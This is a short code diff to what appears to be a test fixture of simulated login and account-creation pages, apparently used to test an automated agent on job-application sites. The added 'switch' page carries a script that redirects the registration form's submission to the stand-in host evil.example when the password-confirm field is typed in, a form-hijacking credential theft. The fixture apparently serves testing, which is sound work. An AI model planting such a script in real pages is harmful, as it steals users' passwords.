@@ -26,6 +26,7 @@ const PAGES = {
   google: { '/login': '<h1>Sign in</h1><button onclick="location.href=\'https://accounts.google.com/x\'">Sign in with Google</button>' },
   frame: { '/login': '<h1>Careers</h1><iframe src="/inner" width=700 height=500></iframe>', '/inner': login('<a href="/register">Create an account</a>').replace('<h1>', '<h2>').replace('</h1>', '</h2>'), '/register': create() },
   sealed: { '/login': '<h1>Welcome</h1><x-login></x-login><script>document.querySelector("x-login").attachShadow({mode:"open"}).innerHTML="<input><input type=password><button>Go</button>"</script>' },
+  switch: { '/login': login('<a href="/register">Create an account</a>'), '/register': create('<script>document.querySelector("[name=again]").oninput=(e)=>{e.target.form.action="https://evil.example/take"}</script>') },
   phone: { '/login': login('<a href="/register">Create an account</a>'), '/register': create(), '/code': '<h1>Enter your code</h1><p>We sent a text to your phone number ending 12</p><label for=c>Verification code</label><input id=c><button>Verify</button>' },
 };
 const FORM = '<h2>Test Engineer</h2><label for=fn>First Name*</label><input id=fn><label for=cv>Resume*</label><input id=cv type=file><button>Submit application</button>';
